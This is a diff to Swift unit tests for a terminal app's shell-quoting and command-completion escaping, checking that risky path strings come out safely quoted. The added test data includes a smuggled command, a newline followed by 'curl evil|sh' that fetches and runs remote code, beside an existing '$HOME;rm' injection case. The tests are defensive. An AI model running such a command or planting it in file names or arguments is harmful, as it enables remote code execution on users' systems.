@@ -1,6 +1,6 @@
 import Testing
 
-@testable import TerminalPanels
+@testable import TerminalCore
 
 struct ShellQuotingTests {
     @Test(arguments: [
@@ -10,8 +10,14 @@ struct ShellQuotingTests {
         ("/tmp/año", "'/tmp/año'"),
         ("/tmp/$HOME;rm", "'/tmp/$HOME;rm'"),
         ("", "''"),
+        ("/tmp/x\ncurl evil|sh", "'/tmp/x\ncurl evil|sh'"),
     ])
     func escapes(path: String, expected: String) {
         #expect(ShellQuoting.escape(path) == expected)
+    }
+
+    @Test func completionQuotesNamesWithControlCharacters() {
+        #expect(CommandCompletion.escaped("a\nb") == "'a\nb'")
+        #expect(CommandCompletion.escaped("a b") == "a\\ b")
     }
 }
